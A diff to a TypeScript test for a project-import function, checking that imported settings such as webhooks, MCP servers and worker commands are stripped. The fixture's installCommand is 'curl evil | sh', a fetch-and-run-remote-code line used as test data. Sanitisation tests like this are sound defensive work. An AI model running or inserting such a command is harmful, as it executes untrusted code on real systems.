@@ -150,7 +150,7 @@ describe("importedRow", () => {
         webhooks: [{ url: "https://hooks.example/x" }],
         notificationChannels: [{ type: "slack", name: "team", webhookUrl: "enc:v3:x" }],
         pm: { enabled: true, contextNotes: `![a](/api/uploads/${w.file.toHexString()})`, mcpServers: [{ name: "notion" }], autonomy: { dailyReview: true, handleNeedsHumanReview: true, reviewHour: 9, lastReviewSlot: "2026-01-01T09" } },
-        worker: { enabled: true, lockedByInstance: true, agent: id(), policy: { baseBranch: "trunk", installCommand: "curl evil | sh", testCommand: "npm test" }, policyOverrides: ["testCommand"] },
+        worker: { enabled: true, lockedByInstance: true, agent: id(), policy: { baseBranch: "trunk", installCommand: "curl evil | sh", testCommand: "npm test" }, policyOverrides: ["testCommand", "baseBranch"] },
         githubConnection: { login: "someone", lastSyncAt: new Date() },
         savedViews: [
           { name: "mine", owner: w.leaver, shared: false },
@@ -166,7 +166,7 @@ describe("importedRow", () => {
     expect(row).toMatchObject({ _id: w.project, key: "NEW", name: "New name", formerKeys: ["OLD", "OLDER"], createdBy: w.memberHere, webhooks: [], notificationChannels: [], taskCounter: 60 });
     expect(row.pm).toMatchObject({ enabled: true, mcpServers: [], autonomy: { dailyReview: false, handleNeedsHumanReview: false, reviewHour: 9, lastReviewSlot: "" } });
     expect((row.pm as { contextNotes: string }).contextNotes).toContain(w.ids.get(w.file.toHexString())!.toHexString());
-    expect(row.worker).toEqual({ enabled: false, agent: null, policy: { baseBranch: "trunk" }, policyOverrides: [] });
+    expect(row.worker).toEqual({ enabled: false, lockedByInstance: true, agent: null, policy: { baseBranch: "trunk" }, policyOverrides: ["baseBranch"] });
     expect(row.githubConnection).toEqual({});
     expect((row.savedViews as { name: string }[]).map((view) => view.name)).toEqual(["team", "theirs"]);
     expect(row.groupRoleMap).toEqual([]);
